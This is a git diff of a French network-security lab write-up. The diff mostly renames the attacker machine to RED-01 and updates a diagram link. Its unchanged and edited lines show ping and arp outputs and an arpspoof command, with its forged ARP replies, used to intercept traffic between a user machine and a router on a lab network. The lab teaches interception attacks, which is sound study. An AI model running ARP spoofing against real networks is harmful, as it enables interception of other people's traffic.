@@ -1,8 +1,8 @@
 ## Schéma du réseau
 
-<img width="698" height="358" alt="20250922_10h25m03s_grim" src="https://github.com/user-attachments/assets/86a93df7-e935-4d28-8335-9de9554213a7" />
+<img width="820" height="420" alt="20250924_16h55m13s_grim" src="https://github.com/user-attachments/assets/3bc1dfdd-af0b-41f0-9d72-5f7cd3aaa2d8" />
 
-Comme représenté sur ce schéma, le réseau employé dans le cadre de ce labo simule un réseau local simple, connectant une machine utilisateur à Internet. Une machine malveillante (Red) est parvenue à accéder au réseau local par le biais du switch. Les configurations des dispositifs sont disponibles ici.
+Comme représenté sur ce schéma, le réseau employé dans le cadre de ce labo simule un réseau local simple, connectant une machine utilisateur à Internet. Une machine malveillante (RED-01) est parvenue à accéder au réseau local par le biais du switch. Les configurations des dispositifs sont disponibles ici.
 
 ## Fonctionnement
 
@@ -22,7 +22,7 @@ PING linux.org (172.67.73.26) 56(84) bytes of data.
 ```
 
 ```
-root@Red-01:~# ping linux.org 
+root@RED-01:~# ping linux.org 
 PING linux.org (172.67.73.26) 56(84) bytes of data.
 64 bytes from 172.67.73.26: icmp_seq=2 ttl=55 time=27.7 ms
 64 bytes from 172.67.73.26: icmp_seq=3 ttl=55 time=16.9 ms
@@ -39,7 +39,7 @@ root@IT-01:~# arp -a
 ```
 
 ```
-root@Red-01:~# arp -a
+root@RED-01:~# arp -a
 ? (10.1.0.1) at 02:42:32:bb:44:00 [ether] on eth0
 ? (10.1.0.254) at c2:01:16:4c:00:00 [ether] on eth0
 ```
@@ -74,7 +74,7 @@ L'IP forwarding permettra à la machine IT-01 de se comporter comme un routeur.
 > 5. Utilisez arpspoof sur RED-01 pour intercepter le trafic entre IT-01 et RT-01.
 
 ```
-root@Red-01:~# arpspoof -i eth0 -t 10.1.0.1 -r 10.1.0.254
+root@RED-01:~# arpspoof -i eth0 -t 10.1.0.1 -r 10.1.0.254
 2:42:39:9e:d2:0 2:42:32:bb:44:0 0806 42: arp reply 10.1.0.254 is-at 2:42:39:9e:d2:0
 2:42:39:9e:d2:0 c2:1:16:4c:0:0 0806 42: arp reply 10.1.0.1 is-at 2:42:39:9e:d2:0
 2:42:39:9e:d2:0 2:42:32:bb:44:0 0806 42: arp reply 10.1.0.254 is-at 2:42:39:9e:d2:0
